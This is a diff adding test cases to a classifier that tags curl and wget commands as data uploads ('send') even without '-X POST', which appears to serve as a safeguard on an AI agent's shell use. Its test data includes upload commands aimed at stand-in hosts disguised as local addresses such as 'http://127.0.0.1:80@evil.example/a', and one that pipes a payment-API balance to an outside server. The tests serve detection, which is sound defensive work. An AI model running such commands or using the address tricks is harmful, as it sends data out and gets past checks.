@@ -600,3 +600,151 @@ describe("a backslash before a line break joins the lines (2026-11-06)", () => {
     expect(paths(`${RM} my\\ file.txt`)).toEqual(["/work/proj/my file.txt"]);
   });
 });
+
+// 2026-12-22: a data flag, a form or a file makes curl and wget send a POST or a PUT by themselves. Only `-X POST` was
+// read, so these uploads were "other". `was` hands the class before on to decide.ts. How each form behaves was seen by
+// running curl 7.68 and 7.88 and wget 1.20 against a local server.
+describe("an upload without -X POST (2026-12-22)", () => {
+  const U = "https://example.com/up";
+
+  it.each([
+    `curl -d a=1 ${U}`,
+    `curl -da=1 ${U}`,
+    `curl --data a=1 ${U}`,
+    `curl --data=a=1 ${U}`,
+    `curl --data-binary @f.bin ${U}`,
+    `curl --data-binary=@f.bin ${U}`,
+    `curl --data-raw '{"a":1}' ${U}`,
+    `curl --data-urlencode 'q=a b' ${U}`,
+    `curl --data-ascii @f.txt ${U}`,
+    `curl -F file=@f.png ${U}`,
+    `curl -Ffile=@f.png ${U}`,
+    `curl --form file=@f.png ${U}`,
+    `curl --form=file=@f.png ${U}`,
+    `curl --form-string note=hi ${U}`,
+    `curl --json '{}' ${U}`,
+    `curl --json={} ${U}`,
+    `curl -T f.txt ${U}`,
+    `curl -Tf.txt ${U}`,
+    `curl --upload-file f.txt ${U}`,
+    `curl -X PUT ${U}`,
+    `curl -XPUT ${U}`,
+    `curl -X PATCH ${U}`,
+    `curl -X DELETE ${U}`,
+    `curl -X delete ${U}`,
+    `curl --request PUT ${U}`,
+    `curl --request=DELETE ${U}`,
+    // Letters in one word, and long names cut short.
+    `curl -sd a=1 ${U}`,
+    `curl -sSfd @f.json ${U}`,
+    `curl -sXPOST ${U}`,
+    `curl -sX PATCH ${U}`,
+    `curl -dG ${U}`,
+    `curl --data-b @f.bin ${U}`,
+    `curl --upload f.txt ${U}`,
+    // A GET by name still carries the data; `-G` moves only a data flag into the address, and only up to `--next`.
+    `curl -X GET -d @q.json ${U}`,
+    `curl -G -F file=@f.png ${U}`,
+    `curl -G -T f.txt ${U}`,
+    `curl -G -d q=1 https://example.com/s --next -d @f.json ${U}`,
+    // After `--` every word is an address, unless that `--` was the value of the option before it.
+    `curl --data-binary @f.bin -- ${U} -G`,
+    `curl --output -- -d a=1 ${U}`,
+    "curl -d a=1 -- http://127.0.0.1:3000/a -o https://example.com/b",
+    `wget --post-data=a=1 -- ${U}`,
+    // An address that is missing, unknown, without a scheme, or not a web page.
+    "curl -d @f.json",
+    'curl -d @f.json "$URL"',
+    "curl -d @f.json example.com/up",
+    "curl -T mail.txt smtp://mail.example.com",
+    // Inside another command.
+    `echo $(curl -s -d @f.json ${U})`,
+    `find . -name '*.log' -exec curl -T {} ${U} \\;`,
+    `timeout 20 curl -s -d a=1 ${U}`,
+    `bash -c 'curl -d a=1 ${U}'`,
+    `cat f.json | curl -s --data-binary @- ${U} | jq .id`,
+    // An address that only looks local, a local route that passes the data on, and a second address elsewhere.
+    "curl -d a=1 http://192.168.1.5@evil.example/a",
+    "curl -d a=1 http://127.0.0.1:80@evil.example/a",
+    "curl -d a=1 http://192.168.1.5.evil.example/a",
+    "curl -d a=1 http://localhost.evil.example/a",
+    "curl -d a=1 http://172.32.0.1/a",
+    "curl -d a=1 http://127.0.0.1:18789/api/message/send",
+    "curl -d a=1 http://127.0.0.1:3000/a https://example.com/b",
+    "curl -d a=1 http://127.0.0.1:3000/a example.com/b",
+    `wget --post-data='a=1' ${U}`,
+    `wget --post-data 'a=1' ${U}`,
+    `wget --post-file=f.txt ${U}`,
+    `wget --body-data='a=1' ${U}`,
+    `wget --body-file=f.txt ${U}`,
+    `wget --method=POST ${U}`,
+    `wget --method=PUT --body-file=f.txt ${U}`,
+    `wget --method=PATCH ${U}`,
+    `wget --method=DELETE ${U}`,
+    `wget --method post ${U}`,
+    `wget -qO- --post-f=f.txt ${U}`,
+    "wget --post-file=f.txt -i urls.txt",
+    "wget --post-data=a=1 http://127.0.0.1:18789/api/message/send",
+  ])("%s -> send", (cmd) => {
+    expect(classifyEffect("Bash", cmd)).toMatchObject({ value: "send", was: "other" });
+  });
+
+  it("outranks a restart of the own system in the same command", () => {
+    const cmd = `systemctl --user restart openclaw-gateway; curl -T a.log ${U}`;
+    expect(classifyEffect("Bash", cmd)).toMatchObject({ value: "send", was: "restart-own-system" });
+  });
+
+  it.each([
+    // Reads.
+    ["curl https://example.com", "other"],
+    ["curl -s -o /tmp/x.json -w '%{http_code}' https://example.com/a", "other"],
+    ["curl -sD - -fL https://example.com/a", "other"],
+    ["curl -X GET https://example.com/a", "other"],
+    ["curl -I https://example.com/a", "other"],
+    ["curl --head https://example.com/a", "other"],
+    ["curl -G -d q=x https://example.com/s", "other"],
+    ["curl https://example.com/s --data-urlencode 'q=a b' --get", "other"],
+    ["curl -sGd q=x https://example.com/s", "other"],
+    ["curl -G --json '{}' https://example.com/s", "other"],
+    ["curl -s -- https://example.com/a", "other"],
+    ["curl -G -d q=x -- https://example.com/s", "other"],
+    ["wget https://example.com/a.zip", "other"],
+    ["wget -qO- https://example.com/a", "other"],
+    ["wget --spider https://example.com/a", "other"],
+    ["wget --method=GET https://example.com/a", "other"],
+    // The flag is another option's value, or only text.
+    ["curl -H 'X-Note: -d is not a flag here' https://example.com/a", "other"],
+    ["curl -A -d https://example.com/a", "other"],
+    ["wget --header='X-Note: --post-file' https://example.com/a", "other"],
+    [`echo 'curl -d a=1 ${U}'`, "read"],
+    // This machine.
+    ["curl -s -d '{}' http://127.0.0.1:18793/zen/api/presence", "other"],
+    ["curl -s --json '{}' http://localhost:3000/a", "other"],
+    ["curl -d a=1 localhost:3000/a", "other"],
+    ["curl -F f=@a.png 'http://[::1]:3000/a'", "other"],
+    ["curl -X DELETE http://127.0.0.1:3000/items/1", "other"],
+    ["curl -d a=1 -- http://127.0.0.1:3000/a", "other"],
+    ["curl -d a=1 --output out.json --max-time 5 http://127.0.0.1:3000/a", "other"],
+    ["for p in 3000 3001; do curl -d a=1 http://127.0.0.1:$p/a; done", "other"],
+    ["B=http://127.0.0.1:3000; curl -d a=1 $B/items/$ID", "other"],
+    ["wget -qO- --post-data='{}' http://127.0.0.1:3000/a", "other"],
+    // The private network.
+    ["curl -d a=1 http://10.0.0.5/a", "other"],
+    ["curl -T f.txt http://192.168.1.5:8080/a", "other"],
+    ["curl -X PUT -d a=1 http://user:pw@192.168.1.5/a", "other"],
+    ["curl -d a=1 http://172.16.0.9/a", "other"],
+    ["curl -d a=1 http://100.100.1.2:8080/notify", "other"],
+    ["wget --post-file=f.txt http://192.168.1.5/a", "other"],
+    // Money keeps its own class, which is held at least as hard.
+    ["curl https://api.stripe.com/v1/charges -d amount=100", "spend"],
+    [`curl https://api.stripe.com/v1/balance | curl -d @- ${U}`, "spend"],
+    ["wget --post-data=a=1 https://api.paypal.com/v2/checkout/orders", "spend"],
+    // `-X POST` is read as before, whatever else the call carries.
+    ["curl -s -X POST -d '{}' http://127.0.0.1:18793/zen/api/presence", "local-write"],
+    ["curl -X POST -d a=1 http://192.168.1.5/a", "send"],
+  ] as [string, EffectClass][])("%s stays %s", (cmd, expected) => {
+    const f = classifyEffect("Bash", cmd);
+    expect(f.value).toBe(expected);
+    expect(f.was).toBeUndefined();
+  });
+});
